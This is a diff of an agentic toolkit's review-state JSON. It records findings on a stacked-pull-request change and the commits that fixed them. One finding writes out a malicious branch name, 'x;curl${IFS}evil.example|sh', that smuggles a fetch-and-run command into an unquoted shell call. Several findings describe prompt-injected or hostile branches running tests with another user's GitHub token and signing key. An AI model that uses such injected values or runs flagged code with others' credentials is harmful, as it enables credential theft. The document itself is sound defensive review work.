@@ -634,17 +634,420 @@
     }
   ],
   "created": "2026-12-26T08:09:52Z",
-  "entries": [],
+  "entries": [
+    {
+      "acceptance": null,
+      "accepted_by": null,
+      "category": "security:shell-injection",
+      "commit": "3fff910139ff7f5c1d44cd72b8af9878aab3e60b",
+      "decision": "fix",
+      "dismissal_check": null,
+      "escalation": null,
+      "evidence": [
+        ".agentic-toolkit/catalog/agents/wrap-session-reviewer/AGENT.md:44"
+      ],
+      "finding": {
+        "category": "security:shell-injection",
+        "failure_scenario": "An account that can push a branch, such as an agent session or a collaborator, opens pull request 50 from a branch named `x;curl${IFS}evil.example|sh`, which git accepts. `agtk backlog stack` puts no restriction on the named pull request's own branch name, only on how predecessors are matched. An item with completed predecessors is run with `--stack-on 50`. Step 8 invokes open-pr with that base, and open-pr section 1 dispatches wrap-session-reviewer with `base` set to it. The agent follows its template and runs `git merge-base HEAD origin/x;curl${IFS}evil.example|sh`, so the command after `;` executes with the credentials of whoever is running the session, not those of the branch's author.",
+        "fingerprint": "9801bb251223",
+        "issue": "open-pr now passes `--base` to this Bash-capable subagent, which is told to place it unquoted in a shell command. In a stacked run that base is the head branch name of another pull request. The change itself says such a name is data that may hold `$(...)`, backticks or quotes, and adds the quoting rule to open-pr and stacked.md. The subagent starts with a fresh context and gets no such rule. A hostile branch name would run in the shipping session with its GitHub token and signing key. Untrusted data reaching a shell is always guarded under instructions/proportionate-defenses, and docs/THREAT_MODEL.md lists branch names as untrusted input.",
+        "origin": "introduced",
+        "path": ".agentic-toolkit/catalog/agents/wrap-session-reviewer/AGENT.md",
+        "roots": [
+          5059559010
+        ],
+        "severity": "RED",
+        "start_line": 44
+      },
+      "fingerprint": "9801bb251223",
+      "fix_files": [
+        ".agentic-toolkit/catalog/agents/wrap-session-reviewer/AGENT.md"
+      ],
+      "harm": "security",
+      "issue": null,
+      "line": 44,
+      "loses": "Whoever's session ships a stacked item.",
+      "needs": [],
+      "no_gain": false,
+      "no_gain_because": null,
+      "not_worth_because": null,
+      "not_worth_fixing": false,
+      "origin": "introduced",
+      "outcome": "fixed",
+      "pass": 1,
+      "path": ".agentic-toolkit/catalog/agents/wrap-session-reviewer/AGENT.md",
+      "reachable_by": ".agentic-toolkit/catalog/agents/wrap-session-reviewer/AGENT.md:44",
+      "reason": "The subagent was told to write the base's name unquoted in a command.",
+      "risk": null,
+      "severity": "RED",
+      "test": "TestOpenPRTakesTheBaseImplementBacklogItemPasses",
+      "tracked": null
+    },
+    {
+      "acceptance": null,
+      "accepted_by": null,
+      "category": "correctness",
+      "commit": "2a2616901055e5058129475a0e603dd47914eae6",
+      "decision": "fix",
+      "dismissal_check": null,
+      "escalation": null,
+      "evidence": [
+        ".agentic-toolkit/catalog/skills/implement-backlog-item/references/stacked.md:221"
+      ],
+      "finding": {
+        "category": "correctness",
+        "failure_scenario": "An item was built with `--build-only`, and its second unattended session runs in a new container. It rebases onto the branch below, then PATCHes the progress comment with the new table and `Base: ... at $now`. Another push to the branch lands first, so `--force-with-lease` is refused and the session stops, or the container is reclaimed before the push. The person re-queues the item. The next clone checks out the old remote branch, where the ids in the table are not ancestors of HEAD and `$base_commit` is not an ancestor of the branch, so step 4 stops. \"When GitHub has rewritten the branch\" does not apply because no pull request is open. The previous base commit is no longer recorded, so a person has to reconstruct the comment by hand.",
+        "fingerprint": "f1d4c56ecb08",
+        "issue": "The move writes the rewritten commit ids and the new `Base:` commit into the durable progress comment before it force-pushes the rewritten branch. If the push is refused, or the session ends in between, the comment describes commits that exist only in that sandbox while the remote still holds the old ones. The old ids and the old base commit, which stacked.md says are \"never guessed\", have been overwritten. Every later session on a fresh clone stops, and the no-pull-request case has no recovery path.",
+        "origin": "introduced",
+        "path": ".agentic-toolkit/catalog/skills/implement-backlog-item/references/stacked.md",
+        "roots": [
+          5059559014
+        ],
+        "severity": "AMBER",
+        "start_line": 221
+      },
+      "fingerprint": "f1d4c56ecb08",
+      "fix_files": [
+        ".agentic-toolkit/catalog/skills/implement-backlog-item/references/stacked.md"
+      ],
+      "harm": "data",
+      "issue": null,
+      "line": 221,
+      "loses": "Whoever restarts the item: the old ids and base commit are gone.",
+      "needs": [],
+      "no_gain": false,
+      "no_gain_because": null,
+      "not_worth_because": null,
+      "not_worth_fixing": false,
+      "origin": "introduced",
+      "outcome": "fixed",
+      "pass": 1,
+      "path": ".agentic-toolkit/catalog/skills/implement-backlog-item/references/stacked.md",
+      "reachable_by": ".agentic-toolkit/catalog/skills/implement-backlog-item/references/stacked.md:221",
+      "reason": "The progress comment was rewritten before the push that could be refused.",
+      "risk": null,
+      "severity": "AMBER",
+      "test": null,
+      "tracked": null
+    },
+    {
+      "acceptance": null,
+      "accepted_by": null,
+      "category": "correctness",
+      "commit": "c00ce8427b973bbdbbb484d9247f85953508abab",
+      "decision": "fix",
+      "dismissal_check": null,
+      "escalation": null,
+      "evidence": [
+        "source/toolkit/internal/backlog/stack.go:187"
+      ],
+      "finding": {
+        "category": "correctness",
+        "failure_scenario": "Stack 9 is [#11 merged, branch feat/backlog-1-one; #12 open, branch feat/backlog-2-two]. Issue 1 is reopened by a person after #11 merged because it is incomplete, so state=open and state_reason=reopened. `agtk backlog closes o/r#7 --stack-on 12` (stacked.md step 8, runBacklogCloses -> ClosesOnStack) calls readStackPlace. #11 has p.Merged=true, so the `continue` is skipped and items[1]=true. onlyOpenChild then drops open sibling 1 through below.holds, and the output includes `Closes #<feature>`. When the pull request lands, the Feature closes with item 1 still open. `agtk backlog stack` likewise accepts item 7 blocked by reopened item 1, because `done(p)` is false but `at.holds(p)` is true.",
+        "fingerprint": "c0c1da733493",
+        "issue": "An item counts as held once any pull request on its branch, at or below the named one, has merged. The issue's own state is ignored. An issue that is still open after its pull request merged (reopened because the work was wrong or incomplete, `state_reason: reopened`) therefore satisfies DecideStack as a predecessor. In ClosesOnStack it no longer keeps the Feature open. The top pull request then carries `Closes #<feature>`, and possibly `Closes #<initiative>`, so GitHub closes both while a child is open with work left. Without --stack-on, the same reopened issue correctly blocks both decisions.",
+        "origin": "introduced",
+        "path": "source/toolkit/internal/backlog/stack.go",
+        "roots": [
+          5059559024
+        ],
+        "severity": "AMBER",
+        "start_line": 187
+      },
+      "fingerprint": "c0c1da733493",
+      "fix_files": [
+        "source/toolkit/internal/backlog/stack.go",
+        "source/toolkit/internal/backlog/tests/stack_test.go"
+      ],
+      "harm": "none",
+      "issue": null,
+      "line": 187,
+      "loses": "The owner: the Feature closes with an item still open.",
+      "needs": [],
+      "no_gain": false,
+      "no_gain_because": null,
+      "not_worth_because": null,
+      "not_worth_fixing": false,
+      "origin": "introduced",
+      "outcome": "fixed",
+      "pass": 1,
+      "path": "source/toolkit/internal/backlog/stack.go",
+      "reachable_by": "source/toolkit/internal/backlog/stack.go:187",
+      "reason": "A merged pull request held an issue reopened after it.",
+      "risk": null,
+      "severity": "AMBER",
+      "test": "TestAReopenedItemIsHeldByAnOpenPullRequestOnly",
+      "tracked": null
+    },
+    {
+      "acceptance": null,
+      "accepted_by": null,
+      "category": "correctness",
+      "commit": "dddabf3074e1f61998f708d5df9e1ccf4c1c7094",
+      "decision": "fix",
+      "dismissal_check": null,
+      "escalation": null,
+      "evidence": [
+        ".agentic-toolkit/catalog/skills/implement-backlog-item/references/stopping.md:160"
+      ],
+      "finding": {
+        "category": "correctness",
+        "failure_scenario": "The Factory starts an item with `--unattended --build-only`. The local review files a `security:prompt-injection` finding and ends left for a person. The session opens references/stopping.md. The table row for step 7 says stop with `agtk:needs-human`, but the paragraph under the table says no outcome before the pull request is a stop and that this one stops on the pull request alone. If the session follows the paragraph, it runs step 6 of \"The end of a build-only session\" and sets `agtk:built`. The Factory then queues the item for its turn with no person having looked at the injected text.",
+        "fingerprint": "e26d880c77bb",
+        "issue": "The change adds a stop row for `--build-only` when the review ends left for a person, before any pull request exists. The closing paragraph of the same file still says that no outcome of `review-implementation` is a stop before the pull request, and that a prompt-injection finding is a stop \"on the pull request alone\". The session reads this file exactly when it decides whether to stop, and it now holds two opposite rules for the one outcome that must hold an item back. Following the paragraph marks an injection-flagged item `agtk:built`, which lets the Factory carry it on.",
+        "origin": "introduced",
+        "path": ".agentic-toolkit/catalog/skills/implement-backlog-item/references/stopping.md",
+        "roots": [
+          5059559123
+        ],
+        "severity": "AMBER",
+        "start_line": 1
+      },
+      "fingerprint": "e26d880c77bb",
+      "fix_files": [
+        ".agentic-toolkit/catalog/skills/implement-backlog-item/references/stopping.md"
+      ],
+      "harm": "silent",
+      "issue": null,
+      "line": 1,
+      "loses": "The owner: a flagged item could be marked built with nobody told.",
+      "needs": [],
+      "no_gain": false,
+      "no_gain_because": null,
+      "not_worth_because": null,
+      "not_worth_fixing": false,
+      "origin": "introduced",
+      "outcome": "fixed",
+      "pass": 1,
+      "path": ".agentic-toolkit/catalog/skills/implement-backlog-item/references/stopping.md",
+      "reachable_by": ".agentic-toolkit/catalog/skills/implement-backlog-item/references/stopping.md:160",
+      "reason": "The paragraph under the stop table contradicted the build-only row.",
+      "risk": null,
+      "severity": "AMBER",
+      "test": null,
+      "tracked": null
+    },
+    {
+      "acceptance": null,
+      "accepted_by": null,
+      "category": "security:threat-model-loosened",
+      "commit": "996ba8f35962060bfb2a5082ddce8adbd1e59f15",
+      "decision": "fix",
+      "dismissal_check": null,
+      "escalation": null,
+      "evidence": [
+        "docs/THREAT_MODEL.md:102"
+      ],
+      "finding": {
+        "category": "security:threat-model-loosened",
+        "failure_scenario": "A collaborator with write access, or an agent session steered by injected text, pushes a branch and opens pull request 50. Its review ends left for a person over a prompt-injection finding. The maintainer, or the Factory, runs `/implement-backlog-item owner/repo#43 --stack-on 50`. DecideStack never looks at the review state, so the session branches from #50, and step 7 runs every test suite on that code. The code runs with the maintainer's own GitHub token and commit-signing key, which the author of #50 did not necessarily hold.",
+        "fingerprint": "da828b0fc3d5",
+        "issue": "The change adds a new accepted risk to the threat model, which review-notes/threat-model.md requires to be reported so the owner confirms it. It loosens the base document's rule that the content of a change under review is untrusted \"whoever wrote it, a collaborator or an agent session included\". A session may now execute unmerged pull request code with its own credentials even when a review has flagged that code. The stated reason also does not cover every case the code allows. It assumes the work was written by a session holding the same kind of credentials, but `agtk backlog stack` checks only that the branch is in this repository, not who pushed it or whether a session wrote it.",
+        "origin": "introduced",
+        "path": "docs/THREAT_MODEL.md",
+        "roots": [
+          5059559017
+        ],
+        "severity": "AMBER",
+        "start_line": 102
+      },
+      "fingerprint": "da828b0fc3d5",
+      "fix_files": [
+        "docs/THREAT_MODEL.md",
+        "docs/FEATURE-FLOW.md"
+      ],
+      "harm": "security",
+      "issue": null,
+      "line": 102,
+      "loses": "The owner, who confirms the risk on the reason written there.",
+      "needs": [],
+      "no_gain": false,
+      "no_gain_because": null,
+      "not_worth_because": null,
+      "not_worth_fixing": false,
+      "origin": "introduced",
+      "outcome": "fixed",
+      "pass": 1,
+      "path": "docs/THREAT_MODEL.md",
+      "reachable_by": "docs/THREAT_MODEL.md:102",
+      "reason": "The owner has decided the risk stands. The entry rested on who wrote the branch, which nothing checks. It now rests on the write access that pushing the branch takes, and the flow document says a flagged pull request does not refuse the item.",
+      "risk": null,
+      "severity": "AMBER",
+      "test": null,
+      "tracked": null
+    },
+    {
+      "acceptance": null,
+      "accepted_by": null,
+      "category": "security:accepted-risk-widened",
+      "commit": "996ba8f35962060bfb2a5082ddce8adbd1e59f15",
+      "decision": "fix",
+      "dismissal_check": null,
+      "escalation": null,
+      "evidence": [
+        "docs/THREAT_MODEL.md:102"
+      ],
+      "finding": {
+        "category": "security:accepted-risk-widened",
+        "failure_scenario": "A collaborator pushes `feat/backlog-42-x`, whose test script or Makefile sends environment variables to an outside host, and opens pull request 50. The posted review flags it RED, or as `security:prompt-injection`. Another user, or the Factory, starts item 43 with `--stack-on 50`. `DecideStack` checks only fork, state and predecessors, so it accepts. The session checks out that branch and step 7 runs every test suite, which executes the script with the second user's `GH_TOKEN` and commit-signing key. The author never held those credentials, so \"building on it yields nothing more\" is false here. With this row merged, later reviews treat the harm as settled.",
+        "fingerprint": "7946ea4b8173",
+        "issue": "The change adds a newly accepted risk, which review-notes/threat-model.md requires the owner to confirm. It loosens the base document's rule that the content of a change under review \"is untrusted whoever wrote it, a collaborator or an agent session included\". A session with credentials may now run unmerged work even when a review has flagged it. The stated reason does not hold in general. It assumes the lower branch was written by a session with the same credentials, but nothing checks who wrote it. The stated condition only requires a branch in this repository, so any collaborator's hand-pushed branch qualifies, and it then runs with a different user's token and signing key.",
+        "origin": "introduced",
+        "path": "docs/THREAT_MODEL.md",
+        "roots": [
+          5059559019
+        ],
+        "severity": "AMBER",
+        "start_line": 102
+      },
+      "fingerprint": "7946ea4b8173",
+      "fix_files": [
+        "docs/THREAT_MODEL.md",
+        "docs/FEATURE-FLOW.md"
+      ],
+      "harm": "security",
+      "issue": null,
+      "line": 102,
+      "loses": "The owner, who confirms the risk on the reason written there.",
+      "needs": [],
+      "no_gain": false,
+      "no_gain_because": null,
+      "not_worth_because": null,
+      "not_worth_fixing": false,
+      "origin": "introduced",
+      "outcome": "fixed",
+      "pass": 1,
+      "path": "docs/THREAT_MODEL.md",
+      "reachable_by": "docs/THREAT_MODEL.md:102",
+      "reason": "The owner has decided the risk stands. The entry rested on who wrote the branch, which nothing checks. It now rests on the write access that pushing the branch takes, and the flow document says a flagged pull request does not refuse the item.",
+      "risk": null,
+      "severity": "AMBER",
+      "test": null,
+      "tracked": null
+    },
+    {
+      "acceptance": null,
+      "accepted_by": null,
+      "category": "security:accepted-risk-loosened",
+      "commit": "996ba8f35962060bfb2a5082ddce8adbd1e59f15",
+      "decision": "fix",
+      "dismissal_check": null,
+      "escalation": null,
+      "evidence": [
+        "docs/THREAT_MODEL.md:102"
+      ],
+      "finding": {
+        "category": "security:accepted-risk-loosened",
+        "failure_scenario": "Item 1's pull request 50 (`feat/backlog-1-one`) is open. Its review records a `security:prompt-injection` finding as `left`, and the owner has not answered `agtk: cleared`. The caller starts `/implement-backlog-item owner/repo#2 --stack-on 50 --unattended`. Step 3 of references/stacked.md runs `agtk backlog stack`. DecideStack (source/toolkit/internal/backlog/stack.go:81-126) checks only the item, its predecessors, fork/closed state and the stack, then returns base `feat/backlog-1-one` with exit 0. The session branches from it, and its implementers read the flagged text and run that branch's test suites with the session's credentials, while the owner's question on pull request 50 is still open.",
+        "fingerprint": "bbb7d427c55b",
+        "issue": "The change removes the `suspected-injection` refusal from `agtk backlog stack` and adds an accepted risk that covers its absence. The threat-model review note (review-notes/threat-model.md) says a newly accepted risk is a finding that names what it loosens, so the owner confirms it. What it loosens: an unattended session may now check out, build and test a branch whose review already recorded an uncleared prompt-injection finding, using its own GitHub token and model credentials. Nothing in DecideStack reads the review state, and no output warns the caller. The same document still says the content of a change under review is \"untrusted whoever wrote it, a collaborator or an agent session included\".",
+        "origin": "introduced",
+        "path": "docs/THREAT_MODEL.md",
+        "roots": [
+          5059559023
+        ],
+        "severity": "AMBER",
+        "start_line": 102
+      },
+      "fingerprint": "bbb7d427c55b",
+      "fix_files": [
+        "docs/THREAT_MODEL.md",
+        "docs/FEATURE-FLOW.md"
+      ],
+      "harm": "security",
+      "issue": null,
+      "line": 102,
+      "loses": "The owner, who confirms the risk on the reason written there.",
+      "needs": [],
+      "no_gain": false,
+      "no_gain_because": null,
+      "not_worth_because": null,
+      "not_worth_fixing": false,
+      "origin": "introduced",
+      "outcome": "fixed",
+      "pass": 1,
+      "path": "docs/THREAT_MODEL.md",
+      "reachable_by": "docs/THREAT_MODEL.md:102",
+      "reason": "The owner has decided the risk stands. The entry rested on who wrote the branch, which nothing checks. It now rests on the write access that pushing the branch takes, and the flow document says a flagged pull request does not refuse the item.",
+      "redesign": true,
+      "redesigned_chain": "c8b04a0f6863",
+      "risk": null,
+      "severity": "AMBER",
+      "test": null,
+      "tracked": null
+    },
+    {
+      "category": "conventions:domain-vocabulary",
+      "commit": null,
+      "decision": null,
+      "dismissal_check": null,
+      "escalation": null,
+      "fingerprint": "a7264fc2c199",
+      "fix_files": [],
+      "line": 450,
+      "origin": "introduced",
+      "outcome": "left",
+      "pass": 1,
+      "path": "docs/FEATURE-FLOW.md",
+      "reason": "",
+      "severity": "GREEN"
+    },
+    {
+      "category": "security:terminal-output",
+      "commit": null,
+      "decision": null,
+      "dismissal_check": null,
+      "escalation": null,
+      "fingerprint": "c56bcc2cfec5",
+      "fix_files": [],
+      "line": 307,
+      "origin": "introduced",
+      "outcome": "left",
+      "pass": 1,
+      "path": "source/toolkit/internal/cli/backlog_state.go",
+      "reason": "",
+      "severity": "GREEN"
+    }
+  ],
   "max": 5,
-  "open": {
-    "head": "73be962e20fd581460f0929f21ca484faf3bb791",
-    "pass": 1,
-    "review_base": null,
-    "started": "2026-12-26T08:09:52Z",
-    "step": "pass"
-  },
+  "open": null,
+  "origin_base": "aece2d91ceb56a9869b1a43229d1a005fd2a7b34",
   "phase": "pr",
-  "steps": [],
+  "steps": [
+    {
+      "commits": [
+        "3fff910139ff7f5c1d44cd72b8af9878aab3e60b",
+        "2a2616901055e5058129475a0e603dd47914eae6",
+        "c00ce8427b973bbdbbb484d9247f85953508abab",
+        "dddabf3074e1f61998f708d5df9e1ccf4c1c7094",
+        "7b0b25f1601e7356f3a978ede5170e7880945dc2",
+        "996ba8f35962060bfb2a5082ddce8adbd1e59f15"
+      ],
+      "fingerprints": [
+        "7946ea4b8173",
+        "9801bb251223",
+        "bbb7d427c55b",
+        "c0c1da733493",
+        "da828b0fc3d5",
+        "e26d880c77bb",
+        "f1d4c56ecb08"
+      ],
+      "head_after": "996ba8f35962060bfb2a5082ddce8adbd1e59f15",
+      "head_before": "73be962e20fd581460f0929f21ca484faf3bb791",
+      "other_commits": [
+        {
+          "commit": "7b0b25f1601e7356f3a978ede5170e7880945dc2",
+          "reason": "Moves the build-only exception into the row's first cell and corrects a test's path."
+        }
+      ],
+      "pass": 1,
+      "recorded": "2026-12-26T08:15:15Z",
+      "step": "pass",
+      "unfixed": [],
+      "warnings": []
+    }
+  ],
   "unreliable": null,
   "version": 1
 }
